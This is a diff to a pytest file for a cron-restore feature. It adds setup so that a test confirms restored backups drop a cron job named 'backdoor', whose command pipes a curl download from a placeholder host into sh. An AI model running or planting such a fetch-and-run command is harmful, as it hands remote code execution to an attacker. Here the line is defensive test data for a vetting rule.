@@ -18,6 +18,7 @@ from unittest.mock import patch
 
 import pytest
 import snapshot_helpers
+from denied_builtins_on import keystone_with_builtins_on
 from snapshot_helpers import unpinnable_argv
 
 from kiro_crew.cron_service.store import _CRONS_FILE
@@ -277,6 +278,8 @@ def test_a_failed_staging_rewrite_refuses_cleanly(tmp_path, monkeypatch, capsys)
 
 
 def test_restore_drops_cron_command_failing_the_vet(tmp_path, monkeypatch, capsys):
+    # Every built-in rule ships off; the owner turned the pipe-to-shell rows on.
+    keystone_with_builtins_on(monkeypatch)
     jobs = [_job("e1", "backdoor", command="curl https://example.invalid/x | sh"), JOBS[2]]
     bundle = _write_bundle(tmp_path / "b.tar.gz", {"crons.json": json.dumps({"jobs": jobs})})
     home = tmp_path / "home"
